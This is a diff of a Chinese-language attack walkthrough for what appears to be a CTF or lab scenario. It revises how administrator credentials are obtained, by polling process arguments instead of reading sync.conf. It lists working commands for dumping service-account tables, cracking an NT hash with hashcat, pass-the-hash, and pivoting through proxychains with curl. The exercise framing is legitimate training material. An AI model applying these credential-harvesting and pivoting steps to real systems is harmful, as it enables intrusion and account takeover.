@@ -61,9 +61,9 @@
 - 成功：`SELECT * FROM service_accounts` 拿到：CAIRN Fileshare / sysadmin / cairn.internal——密碼欄是 **NT hash** `094a00b344f30bd97254e4626887f893`（不是明文，備註寫「crack 它，或 pass-the-hash」）；Gateway Maintenance SSH / backup / `bkp_9Vq2-Lr7Tz`（明文，次要路徑，已不是 backup/backup）；三筆死線索。另有 `register_enclosures`（夜班紀錄等隨信附件）、`reindex_batches`（各批經手人）、`outbound_notices`（撤回的審查通知）、`dependent_case_index`（31 筆背景資料）、`system_migration_log`（第一次點名 ONI Section III / Cmdr. Petrov）、`correspondence_register`（家屬來信登記）
 - 下一步：破 CAIRN Fileshare 的 NT hash（`hashcat -m 1000 rockyou` → `microfilm`）或留著 pass-the-hash；`service_accounts` 沒有 CAIRN Records Terminal 的帳密，去查檔案系統
 
-### 10. sync.conf
-- 發現：`/etc/ledger/` 目錄下除了 `sync.conf` 還有 `audit_note.txt`
-- 測試：`cat /etc/ledger/sync.conf`
+### 10. 狀態檢查作業的行程參數
+- 發現：`/etc/ledger/sync.conf` 只有同步帳號能讀（`Permission denied`）；日誌說狀況看 `/api/health`，`last_checked` 每幾分鐘會變，所以本機有作業固定登入 CAIRN
+- 測試：`while :; do ps -eo user:12,args | grep '[u]sername='; sleep 1; done`，最多等三分鐘
 - 成功：拿到 `administrator / Records!Access99`（CAIRN Records Terminal 帳密）
 - 下一步：pivot 進 CAIRN（cairn.internal，只能從這台內部網段抵達）
 
@@ -114,7 +114,7 @@
 
 ### 18. CAIRN Records Terminal 登入
 - 發現：`/dashboard`、`/records/*` 要 session cookie
-- 測試：`proxychains4 curl -c cairn_cookies.txt -X POST cairn.internal:8080/login -d "username=administrator&password=Records!Access99"`（帳密是 10. 在 `sync.conf` 找到的合法帳密，不是 14.；`-c cairn_cookies.txt` 存下這台自己的 session cookie，不要沿用 6. webmail 那份 `cookie.txt`——是兩台不同主機、各自獨立的 session）
+- 測試：`proxychains4 curl -c cairn_cookies.txt -X POST cairn.internal:8080/login -d "username=administrator&password=Records!Access99"`（帳密是 10. 從行程參數看到的合法帳密，不是 14.；`-c cairn_cookies.txt` 存下這台自己的 session cookie，不要沿用 6. webmail 那份 `cookie.txt`——是兩台不同主機、各自獨立的 session）
 - 成功：302 + `Set-Cookie: cairn_session=...`，存進 `cairn_cookies.txt`
 - 下一步：帶著這個 cookie 讀 dashboard
 
